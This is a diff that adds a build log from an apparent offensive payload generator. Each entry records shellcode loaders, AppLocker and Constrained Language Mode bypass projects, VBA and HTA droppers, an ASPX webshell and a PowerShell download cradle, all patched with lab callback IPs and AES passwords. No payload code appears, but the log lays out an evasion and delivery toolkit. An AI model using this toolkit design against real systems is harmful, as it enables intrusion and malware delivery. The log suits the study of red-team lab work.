@@ -1,0 +1,1661 @@
+=== BUILD 2026-05-05 17:59:48 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      80
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Patching AppLocker Bypass .csproj (shellcode mode, IP: 192.168.150.128) — applocker_msbuild.csproj (PATCHED, shellcode mode, 560654 bytes)
+  [OK]   Patching CLM Bypass .csproj (IP: 192.168.150.128) — clm_bypass_msbuild.csproj (PATCHED, cradle mode, 3569 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 80)
+  [FAIL] Patching ps_runner_cradle.ps1 — exception: [Errno 2] No such file or directory: '/output/delivery/ps_runner_cradle.ps1'
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-05 18:00:36 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      80
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Patching AppLocker Bypass .csproj (shellcode mode, IP: 192.168.150.128) — applocker_msbuild.csproj (PATCHED, shellcode mode, 560654 bytes)
+  [OK]   Patching CLM Bypass .csproj (IP: 192.168.150.128) — clm_bypass_msbuild.csproj (PATCHED, cradle mode, 3569 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 80)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 80)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-05 18:27:13 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      80
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Patching AppLocker Bypass .csproj (shellcode mode, IP: 192.168.150.128) — applocker_msbuild.csproj (PATCHED, shellcode mode, 560654 bytes)
+  [OK]   Patching CLM Bypass .csproj (IP: 192.168.150.128) — clm_bypass_msbuild.csproj (PATCHED, cradle mode, 3569 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 80)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 80)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-05 19:12:32 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Patching AppLocker Bypass .csproj (shellcode mode, IP: 192.168.150.128) — applocker_msbuild.csproj (PATCHED, shellcode mode, 560656 bytes)
+  [OK]   Patching CLM Bypass .csproj (IP: 192.168.150.128) — clm_bypass_msbuild.csproj (PATCHED, cradle mode, 3571 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-05 21:25:48 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 2508 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 2490 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-05 21:26:49 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1866 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1848 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-06 14:51:58 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 5
+Payloads:
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-06 15:10:13 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 5
+Payloads:
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-06 15:23:14 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1866 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1848 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-06 17:36:14 ===
+IP:        192.168.45.201
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-06 17:38:53 ===
+IP:        192.168.45.201
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-06 17:53:10 ===
+IP:        192.168.150.128
+Password:  hJMTNt1EWZEacJ61eJoncQ
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1866 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1848 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-07 06:50:36 ===
+IP:        192.168.45.201
+Password:  IZDvwgYC4fkdwOa09eo2jA
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-07 07:09:19 ===
+IP:        192.168.45.201
+Password:  e0nnORAeADVTiuOuJCaMZg
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-07 22:56:48 ===
+IP:        192.168.150.128
+Password:  m9rFU5eCleAUK0jIpUybzQ
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1866 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1848 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.150.128) — hta_dropper.hta (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Copying ASPX Webshell .aspx (no IP patching needed) — cmd_webshell.aspx (894 bytes, no IP patching)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.150.128, source only) — installutil_bypass.cs (822 bytes, source only — compile on target with csc.exe)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-08 15:22:30 ===
+IP:        192.168.45.201
+Password:  n4QfWLwhCk4zp-QDx1LDiw
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-08 18:32:52 ===
+IP:        192.168.45.201
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-08 19:07:33 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 5
+Payloads:
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-08 19:12:32 ===
+IP:        192.168.150.128
+Password:  om56NKTN4MRnHr0Jcj9FBg
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1866 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1848 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 10:00:43 ===
+IP:        192.168.150.128
+Password:  taki
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1866 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1848 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.150.128) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.150.128, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 10:30:40 ===
+IP:        192.168.45.201
+Password:  _VPhGrqmCHW4ZICXWxOtdg
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 10:34:22 ===
+IP:        192.168.45.201
+Password:  VTmbk6GWuToGWBckgWN4Ig
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 18:13:03 ===
+IP:        192.168.45.201
+Password:  nT2kauGb65wZ0bZXG2wXnA
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 3,4,5
+Payloads:
+  [FAIL] Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — SMA reference still present
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 18:14:23 ===
+IP:        192.168.45.201
+Password:  ZcPdn6KEaiPj47hUBJ9ltA
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 3,4,5
+Payloads:
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 18:21:27 ===
+IP:        192.168.45.201
+Password:  lQf2dQJQDllWgk23-AW1Vg
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (CLEAN cradle, no shellcode) — applocker_msbuild.csproj (CLEAN cradle, 1865 bytes)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 18:22:04 ===
+IP:        192.168.45.201
+Password:  OpwXUEDURhiVRYDVQ4APfQ
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.201) — hta_dropper.hta (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Copying ASPX Webshell .aspx (no IP patching needed) — cmd_webshell.aspx (894 bytes, no IP patching)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.201, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 18:56:07 ===
+IP:        192.168.45.201
+Password:  Q2Bclgr8SH3fG-4ghFhvuw
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 9
+Payloads:
+  [OK]   Building VBA AES inline (ASR-resistant) (inline AES, no HTTP) — vba_runner_aes.vba (557438 bytes, 103936-byte payload inlined, no HTTP at runtime)
+=== BUILD 2026-05-09 19:33:46 ===
+IP:        192.168.45.201
+Password:  axnOGuAAA7FKwKUPakDvuQ
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching VBA WMI Macro .vba (IP: 192.168.45.201) — vba_runner_wmi_dechain.vba (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.201) — hta_dropper.hta (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Copying ASPX Webshell .aspx (no IP patching needed) — cmd_webshell.aspx (894 bytes, no IP patching)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.201, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building VBA AES inline (ASR-resistant) (inline AES, no HTTP) — vba_runner_aes.vba (557231 bytes, 103936-byte payload inlined, no HTTP at runtime)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.201, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-09 19:37:02 ===
+IP:        192.168.45.201
+Password:  K7qp1UGPYBP9EiUQGA1S0Q
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 9
+Payloads:
+  [OK]   Building VBA AES inline (ASR-resistant) (inline AES, no HTTP) — vba_runner_aes.vba (601532 bytes, 103936-byte payload inlined, no HTTP at runtime)
+=== BUILD 2026-05-09 19:40:43 ===
+IP:        192.168.45.201
+Password:  Iqw9vbv-2vB9ih-ZBlIWIQ
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 9
+Payloads:
